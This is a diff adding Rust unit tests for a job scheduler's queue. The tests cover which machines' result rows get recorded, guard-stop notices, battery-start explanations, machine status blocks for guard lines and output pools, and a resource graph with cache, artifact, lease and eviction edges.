+/// [D] pure (links fed by hand; Review 22, should-fix 9): a unit is recorded only from rows a `mine` machine gave.
+/// A job whose rows partly came from a machine that is not the user's (a `shared` runner's first attempt, lost
+/// before the rest reran on a `mine` one) records nothing
+#[test]
+fn a_unit_is_not_recorded_from_rows_another_machine_gave() {
+    saman::block_on_current(async move {
+        let dir = tempfile::tempdir().unwrap();
+        let (q, _rx) = test_queue(dir.path(), None, true);
+        let (mut heard, _answer) = add_heard(&q, "r1");
+        hello(&q, "r1", true, 100);
+        ready(&q, "r1", 8000, &[], &[], 100);
+        let text = "u1 u1\nu2 u2\n";
+        let (r, _plan) = listed_plan(&q, &mut heard, "m1", text, None, 1).await;
+        let rows = json!([
+            {"name": "u1::t", "verdict": "pass", "machine": "stranger"},
+            {"name": "u2::t", "verdict": "pass", "machine": "r1"},
+        ]);
+        finished(
+            &q,
+            &r,
+            json!({"verdict": "Pass", "wall_s": 1.0, "rows": rows}),
+        );
+        assert_eq!(
+            q.lock().records.len(),
+            0,
+            "a stranger's row is never a record"
+        );
+        let (r, _plan) = listed_plan(&q, &mut heard, "m2", text, None, 2).await;
+        let mine = json!([
+            {"name": "u1::t", "verdict": "pass", "machine": "r1"},
+            {"name": "u2::t", "verdict": "pass", "machine": "r1"},
+        ]);
+        finished(
+            &q,
+            &r,
+            json!({"verdict": "Pass", "wall_s": 1.0, "rows": mine}),
+        );
+        assert_eq!(q.lock().records.len(), 2);
+    })
+}
+
+/// [D] pure (Task 33): a guard stop sends one notice that names the job, the rule and the report, once
+#[test]
+fn a_stop_writes_a_report_and_one_notice() {
+    let dir = tempfile::tempdir().unwrap();
+    let (q, _rx) = test_queue(dir.path(), None, false);
+    q.guard_stop(
+        "x1",
+        "stuck (stall)",
+        std::path::Path::new("/state/reports/100-x1.txt"),
+    );
+    let first = q.wait_notices(100);
+    assert_eq!(first.len(), 1, "{first:?}");
+    assert_eq!(first[0].job, "x1");
+    assert!(first[0].text.contains("stuck (stall)"), "{}", first[0].text);
+    assert!(
+        first[0].text.contains("/state/reports/100-x1.txt"),
+        "{}",
+        first[0].text
+    );
+    assert!(q.wait_notices(101).is_empty(), "said once");
+}
+
+/// [D] pure (Task 33): a job that started on battery says so in `jobs why`
+#[test]
+fn a_job_started_on_battery_says_so_in_why() {
+    let dir = tempfile::tempdir().unwrap();
+    let (q, _rx) = test_queue(dir.path(), None, false);
+    let m = forseti::MachineState {
+        name: "local".into(),
+        profile: forseti::Profile::Workstation,
+        now: 100,
+        boot_id: "b".into(),
+        mem_total_mib: 32768,
+        mem_available_mib: 20000,
+        psi: Default::default(),
+        disk_free_gb: 500,
+        disk_total_gb: 1000,
+        disk_unused_gib: 0,
+        disk_health: Default::default(),
+        on_ac: false,
+        last_start: None,
+        last_start_small: false,
+        running: vec![],
+        features: vec![],
+        reachable: true,
+        others: vec![],
+        island: None,
+    };
+    let limits = super::super::local::local_limits(32768, 16).with_battery_ok(true);
+    q.local.note_start("x1", &limits, &m);
+    let lines = q.wait_lines("x1", 100);
+    assert!(lines.iter().any(|l| l.contains("on battery")), "{lines:?}");
+    assert!(q.wait_lines("x2", 100).is_empty());
+}
+
+/// [D] pure (Task 33): the guard's line of a local job shows under the local machine while the job is under it,
+/// and is gone when the guard lets go
+#[test]
+fn the_machine_block_shows_the_guard_view_of_a_local_job() {
+    saman::block_on_current(async move {
+        let dir = tempfile::tempdir().unwrap();
+        let (q, _rx) = test_queue(dir.path(), None, true);
+        let line = super::super::waits::guard_line("x1", 180, 25, 3600);
+        assert_eq!(line, "guard x1: silent 3 min, cpu 25%, 60 min left");
+        q.set_guard_line("x1", Some(line.clone()));
+        let notes = |q: &Queue| {
+            q.machine_block(100)
+                .into_iter()
+                .find(|l| l.name == LOCAL)
+                .unwrap()
+                .notes
+        };
+        assert!(notes(&q).contains(&line), "{:?}", notes(&q));
+        q.set_guard_line("x1", None);
+        assert!(!notes(&q).contains(&line));
+    })
+}
+
+/// [D] pure (Task 33): the local machine's block shows the output pool under it, and the memory ladder's state
+#[test]
+fn the_machine_block_shows_the_pool_and_the_ladder() {
+    use forseti::disk::{DiskItem, DiskReport, ItemKind};
+    let dir = tempfile::tempdir().unwrap();
+    let (q, _rx) = test_queue(dir.path(), None, false);
+    let gb = 1_000_000_000u64;
+    let item = DiskItem {
+        id: "pool/p/private/author/tc/target/o1".into(),
+        kind: ItemKind::Output,
+        owner: "p".into(),
+        machine: String::new(),
+        bytes: 2 << 30,
+        last_used: 100,
+        created: 100,
+        name: None,
+        budget_bytes: None,
+        trust: forseti::JobTrust::Private,
+    };
+    q.lock().disk.report(
+        LOCAL,
+        &DiskReport {
+            free: 500 * gb,
+            total: 1000 * gb,
+            ours: item.bytes,
+            quota: None,
+            btrfs_unallocated: None,
+            classes: vec![],
+            changed: vec![item],
+            gone: vec![],
+            fs: vec![],
+            ephemeral: false,
+            hosted: false,
+        },
+        100,
+    );
+    let block = q.machine_block(100 + 3600);
+    let local = block.iter().find(|l| l.name == LOCAL).unwrap();
+    assert!(
+        local
+            .notes
+            .iter()
+            .any(|n| n == "output pool/p/private/author/tc/target/o1: 2048 MiB, idle 1h"),
+        "{:?}",
+        local.notes
+    );
+}
+
+/// [D] pure (Task 39): a running job's graph has the caches and artifacts it uses and the output folders it holds,
+/// and an eviction order not yet answered `evicts` each item it names
+#[test]
+fn the_graph_has_cache_artifact_lease_and_evicts_nodes() {
+    let dir = tempfile::tempdir().unwrap();
+    saman::block_on_current(async move { graph_nodes_body(dir) })
+}
+
+fn graph_nodes_body(dir: tempfile::TempDir) {
+    use forseti::disk::{DiskItem, DiskReport, ItemKind};
+    let (q, _rx) = test_queue(dir.path(), None, true);
+    add(&q, "r1", 600);
+    hello(&q, "r1", true, 100);
+    ready(&q, "r1", 8000, &[], &[], 100);
+    let mut s = job("x1", Priority::P3, 64);
+    s.place.machine = Machine::Runner("r1".into());
+    s.spec.derived.caches = vec![forseti::CacheSpec {
+        name: "cargo-home".into(),
+        inside: "/cache/cargo-home".into(),
+        kind: None,
+        sharing: Default::default(),
+        budget_gib: None,
+        env: vec![],
+        readonly_env: vec![],
+    }];
+    q.submit(s, 100);
+    q.tick(100);
+    let r = current(&q, "x1");
+    admitted(&q, "r1", &r, 64, 100);
+    // an artifact nobody built would keep the job queued: it is set on the running job
+    q.lock()
+        .store
+        .edit("x1", |j| {
+            j.spec.artifacts = vec![forseti::ArtifactUse {
+                name: "hub-grammars".into(),
+                kind: "command".into(),
+                use_: "ro".into(),
+                key: forseti::ArtifactKey("k".repeat(64)),
+                route: None,
+                build: None,
+            }];
+            j.place.pack = Some(super::super::check::PackJob {
+                stage: "nextest".into(),
+                outputs: vec!["target".into()],
+                ..Default::default()
+            });
+        })
+        .unwrap();
+    // an order the machine has not answered: below the floor, one old build folder goes
+    let day = 24 * 3600;
+    let gb = 1u64 << 30;
+    let old = DiskItem {
+        id: "build:old".into(),
+        kind: ItemKind::BuildDir,
+        owner: "p".into(),
+        machine: String::new(),
+        bytes: gb,
+        last_used: 100,
+        created: 100,
+        name: None,
+        budget_bytes: None,
+        trust: forseti::JobTrust::Private,
+    };
+    let report = |free_gb: u64, changed: Vec<DiskItem>| DiskReport {
+        free: free_gb * gb,
+        total: 1000 * gb,
+        ours: changed.iter().map(|i| i.bytes).sum(),
+        quota: None,
+        btrfs_unallocated: None,
+        classes: vec![],
+        changed,
+        gone: vec![],
+        fs: vec![],
+        ephemeral: false,
+        hosted: false,
+    };
+    let now = 100 + 3 * day;
+    {
+        let mut st = q.lock();
+        st.disk.report("r1", &report(500, vec![old]), now);
+        st.disk.report("r1", &report(50, vec![]), now);
+        let order = st
+            .disk
+            .order("r1", &forseti::disk::DiskRules::standard(), now);
+        assert!(order.is_some(), "the machine is below its floor");
+    }
+    q.graph_tick(now);
+    let g = q.graph_at(None);
+    let edge = |from: &str, rel: super::super::graph::Rel, to: &str| {
+        g.edges
+            .iter()
+            .any(|e| e.from == from && e.rel == rel && e.to == to)
+    };
+    use super::super::graph::Rel;
+    assert!(edge("job:x1", Rel::Uses, "cache:cargo-home"), "{g:?}");
+    assert!(edge("job:x1", Rel::Uses, "artifact:hub-grammars"), "{g:?}");
+    assert!(edge("job:x1", Rel::Holds, "lease:target"), "{g:?}");
+    assert!(
+        edge("waiter:order:1", Rel::Evicts, "disk:build:old"),
+        "{g:?}"
+    );
+}
